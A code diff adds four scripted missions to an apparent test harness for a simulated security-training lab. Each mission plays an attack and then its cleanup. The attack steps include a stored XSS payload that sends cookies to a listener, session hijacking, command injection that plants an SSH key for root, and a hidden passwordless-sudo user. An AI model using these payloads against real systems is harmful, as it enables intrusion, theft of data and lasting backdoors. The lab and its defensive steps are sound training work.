@@ -18,6 +18,8 @@ const until = (line, re) => ({ line, until: re });
 const pw = (line, ...a) => ({ line, answers: a });
 const bg = (line) => ({ line, bg: true });
 const FLAG = 'FLAG';
+/* what the output of this step must contain by now */
+const says = (re) => ({ says: re });
 /* per step: commands. A function gets all output so far of this step (and .all = whole mission). */
 const PLAY = {
   'term-perms': [
@@ -343,6 +345,90 @@ const PLAY = {
     ],
     ['labcheck', FLAG],
   ],
+  'pt-key': [
+    ['gobuster dir -u http://shop.tayri.lab -w /usr/share/wordlists/dirs.txt', 'curl http://shop.tayri.lab/old'],
+    ['curl -s -o deploy.key http://shop.tayri.lab/old/deploy.key', 'chmod 600 deploy.key'],
+    ['ssh -i deploy.key deploy@shop.tayri.lab', 'cat customers.csv'],
+    ['defend'],
+    ['ssh ops@web01', 'sudo grep 203.0.113 /var/log/nginx/access.log', find(/GET \/old\/(\S+\.key) HTTP\S+ 200/)],
+    ['sudo rm -r /var/www/shop/old', 'replay', says(/It still ends with/)],
+    [
+      'sudo cat /home/deploy/.ssh/authorized_keys',
+      "sudo sed -i '/laptop/d' /home/deploy/.ssh/authorized_keys",
+      'replay',
+      says(/It is stopped/),
+    ],
+    ['labcheck', FLAG],
+  ],
+  'pt-session': [
+    [
+      'curl -d "author=me" --data-urlencode "body=<b>hello</b>" http://shop.tayri.lab/reviews',
+      'curl http://shop.tayri.lab/reviews',
+    ],
+    [bg('python3 -m http.server 8000')],
+    [
+      `curl -d "author=me" --data-urlencode "body=<script>fetch('http://10.10.14.5:8000/?'+document.cookie)</script>" http://shop.tayri.lab/reviews`,
+      'LISTEN',
+    ],
+    [(o) => `curl -b "session=${o.all.match(/session=(\w+)/)[1]}" http://shop.tayri.lab/admin`],
+    ['defend'],
+    ['ssh ops@web01', 'sudo grep 203.0.113 /var/log/nginx/access.log', find(/"POST (\S+)/)],
+    [
+      `sudo sed -i 's/escape_html = no/escape_html = yes/' /etc/shop/shop.conf`,
+      'sudo systemctl restart nginx',
+      'replay',
+      says(/It still ends with/),
+    ],
+    ['sudo ls /var/lib/php/sessions', 'sudo rm /var/lib/php/sessions/sess_*', 'replay', says(/It is stopped/)],
+    ['labcheck', FLAG],
+  ],
+  'pt-jump': [
+    [pw('ssh deploy@shop.tayri.lab', 'dragon2025')],
+    ['ls -la', 'cat backup-notes.txt', find(/backup@(\S+)/)],
+    ['ssh -i ~/.ssh/files_key backup@files01', 'cat /srv/payroll/2026.csv'],
+    ['defend'],
+    ['ssh ops@files01', 'sudo grep Accepted /var/log/auth.log', find(/for backup from (\S+)/)],
+    [
+      'sudo ufw allow from 10.10.20.5 to any port 22',
+      'sudo ufw allow from 10.10.20.20 to any port 873',
+      'sudo ufw enable',
+    ],
+    ['replay', says(/got a shell on web01[^]*stopped[^]*It is stopped/)],
+    ['exit', 'ssh ops@web01', pw('sudo passwd deploy', 'a-new-password-77', 'a-new-password-77')],
+    ['labcheck', FLAG],
+  ],
+  'pt-backdoor': [
+    ['curl -d "host=127.0.0.1; sudo -l" http://shop.tayri.lab/admin/ping'],
+    [
+      `curl --data-urlencode 'host=127.0.0.1; echo "ssh-ed25519 KEY-learner me" | sudo tee -a /root/.ssh/authorized_keys' http://shop.tayri.lab/admin/ping`,
+    ],
+    ['ssh root@shop.tayri.lab', 'cat /root/vault/cards.csv'],
+    [
+      'useradd helper',
+      pw('passwd helper', 'quiet-door-88', 'quiet-door-88'),
+      'echo "helper ALL=(ALL) NOPASSWD: ALL" >> /etc/sudoers',
+    ],
+    ['exit', pw('ssh helper@shop.tayri.lab', 'quiet-door-88'), 'sudo cat /root/vault/cards.csv'],
+    ['defend'],
+    ['ssh ops@web01', 'sudo grep www-data /var/log/auth.log', find(/COMMAND=\/usr\/bin\/(\w+)/)],
+    [
+      `sudo sed -i 's/ping_tool = on/ping_tool = off/' /etc/shop/shop.conf`,
+      'sudo systemctl restart nginx',
+      `sudo sed -i '/www-data/d' /etc/sudoers`,
+      'replay',
+      says(/It still ends with/),
+    ],
+    [
+      'sudo cat /root/.ssh/authorized_keys',
+      `sudo sed -i '/KEY-learner/d' /root/.ssh/authorized_keys`,
+      'cat /etc/passwd',
+      'sudo userdel -r helper',
+      `sudo sed -i '/helper/d' /etc/sudoers`,
+      'replay',
+      says(/It is stopped/),
+    ],
+    ['labcheck', FLAG],
+  ],
 };
 
 let bad = 0,
@@ -418,6 +504,14 @@ async function play(m) {
       }
       if (cmd === 'WAIT') {
         await Promise.race([bgRun, new Promise((q) => setTimeout(q, 3000))]);
+        continue;
+      }
+      if (cmd.says) {
+        if (!cmd.says.test(o)) fail(m, `step ${i + 1} does not say ${cmd.says}:\n${o.slice(-900)}`);
+        continue;
+      }
+      if (cmd === 'LISTEN') {
+        for (let t = 0; t < 200 && !done(i); t++) await new Promise((q) => setTimeout(q, 10));
         continue;
       }
       const c = typeof cmd === 'string' ? { line: cmd } : cmd;
